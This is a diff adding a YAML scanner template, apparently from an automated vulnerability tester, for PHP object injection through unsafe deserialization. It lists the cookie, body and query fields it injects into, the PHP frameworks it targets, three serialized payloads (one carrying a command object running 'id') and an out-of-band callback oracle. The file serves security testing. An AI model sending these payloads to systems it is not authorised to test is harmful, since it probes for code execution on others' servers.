@@ -1,0 +1,44 @@
+id: deser-php-object-injection
+vuln_class: deserialization
+title: PHP object injection via attacker-controlled serialized input
+tech_signature:
+  surface:
+  - data
+  - cookie
+  - state
+  - object
+  - user
+  - pref
+  - cart
+  backend:
+  - php
+  - laravel
+  - wordpress
+  - magento
+injection_points:
+- in: cookie
+  field: data|state|user|prefs
+- in: json-body
+  field: data|object|payload
+- in: query-param
+  field: data|obj
+payloads:
+- O:8:"stdClass":1:{s:4:"test";s:6:"MARKER";}
+- a:2:{i:0;s:6:"MARKER";i:1;O:4:"Evil":1:{s:3:"cmd";s:2:"id";}}
+- O:+8:"stdClass":0:{}
+mutations:
+- url-encode
+oracle:
+  type: oob-interaction
+  signal: unserialize() instantiates the attacker's object and a magic method (__wakeup/__destruct)
+    fires an observable side effect — an OOB callback to the canary host or a gadget-driven
+    command — confirming object injection
+  detect:
+    oob_callback_received: true
+severity: high
+impact_class: true
+waf_bypass: false
+chaining: []
+sources:
+- corpus: payloadsallthethings
+  ref: Insecure Deserialization/README.md
